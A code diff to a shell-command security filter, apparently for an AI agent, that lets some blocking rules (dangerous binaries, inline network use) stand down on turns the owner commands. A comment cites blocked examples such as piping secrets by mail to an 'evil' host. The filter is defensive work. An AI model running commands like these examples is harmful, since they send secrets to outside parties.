@@ -30,6 +30,7 @@ import { readSourceText } from "./shell-source-text.js";
 import { runsNestedOutput, splitNestedCommands } from "./shell-nested-commands.js";
 import { commandPositions } from "./shell-command-positions.js";
 import { shellSegments } from "./shell-lex.js";
+import { commandedInvokeBins, type CommandedShell } from "./commanded-shell.js";
 
 // Re-exported for the existing public surface (importers reference it from
 // "./shell-policy.js"); the implementation now lives in shell-detectors.ts.
@@ -245,6 +246,10 @@ export function evaluateShellCommand(
   // string rules stay on. Optional so untouched callers/tests fail SAFE
   // (undefined → treated as unconfined → every rule applies).
   sandboxConfined?: boolean,
+  // A chat turn the owner is commanding (commanded-shell.ts): the rules that
+  // limit what a command does to the machine stand down. Absent for every
+  // other run, and for callers that do not know whose turn it is.
+  commanded?: CommandedShell,
 ): SecurityDecision {
   // ── Structural-heuristic switch (see each CONFINED-SKIP comment below) ──
   // Rule groups in this function are best-effort STRING approximations of a
@@ -287,7 +292,7 @@ export function evaluateShellCommand(
   // strictly shortens the text, so a nested encoding bottoms out.
   const decoded = decodeShellEscapes(command);
   if (decoded !== command) {
-    const onDecoded = evaluateShellCommand(decoded, inlineEval, workspace, fileAccessMode, platform, sandboxConfined);
+    const onDecoded = evaluateShellCommand(decoded, inlineEval, workspace, fileAccessMode, platform, sandboxConfined, commanded);
     if (!onDecoded.allowed) {
       return {
         ...onDecoded,
@@ -305,7 +310,7 @@ export function evaluateShellCommand(
   // placeholder for it. Each body is shorter than the command, so this ends.
   const raw = command;
   if (platform !== "win32") {
-    const judge: Judge = (body) => evaluateShellCommand(body, inlineEval, workspace, fileAccessMode, platform, sandboxConfined);
+    const judge: Judge = (body) => evaluateShellCommand(body, inlineEval, workspace, fileAccessMode, platform, sandboxConfined, commanded);
     const source = readSourceText(command);
     const onScript = firstRefusal(source.scripts, "the script a heredoc feeds to a shell", judge);
     if (onScript) return onScript;
@@ -363,7 +368,7 @@ export function evaluateShellCommand(
   // each pipe segment so `grep host /etc/hosts` passes but `host evil.com` /
   // `cat secrets | mail a@evil` is blocked — replaces the old substring rules
   // that false-positived on those words as arguments.
-  const dangerousBin = detectDangerousInvokeBin(command);
+  const dangerousBin = detectDangerousInvokeBin(command, commanded && commandedInvokeBins(commanded));
   if (dangerousBin) {
     return { allowed: false, reason: dangerousBin, userHint: USER_HINTS.commandShell };
   }
@@ -374,7 +379,7 @@ export function evaluateShellCommand(
   // detached-session and inline-program form rules where the structural
   // switch stands the shape rules down, and sudo on a server already running
   // as root.
-  const ruleHit = findCommandRuleHit(command, { egressEnforced, shapeRulesStandDown: !structuralRulesApply, ...SHELL_LOOPBACK_GRANT });
+  const ruleHit = findCommandRuleHit(command, { egressEnforced, shapeRulesStandDown: !structuralRulesApply, ...SHELL_LOOPBACK_GRANT, commanded });
   if (ruleHit) {
     return { allowed: false, reason: commandRuleReason(ruleHit), userHint: USER_HINTS.commandShell, recovery: commandRuleRecovery(ruleHit) };
   }
@@ -407,7 +412,7 @@ export function evaluateShellCommand(
   // that the shell may reach (shell-inline-destinations.ts): checking a local
   // port or talking to a service's control socket from a few lines of Python
   // reaches no farther than a shell client to the same place.
-  if (!egressEnforced) {
+  if (!egressEnforced && !commanded?.network) {
     const heredocPrograms = platform === "win32" ? [] : readSourceText(raw).programs;
     const inlineNet = detectInlineNetwork([...inlinePrograms(command), ...heredocPrograms]);
     if (inlineNet && !inlineProgramLocal(command, heredocPrograms)) {
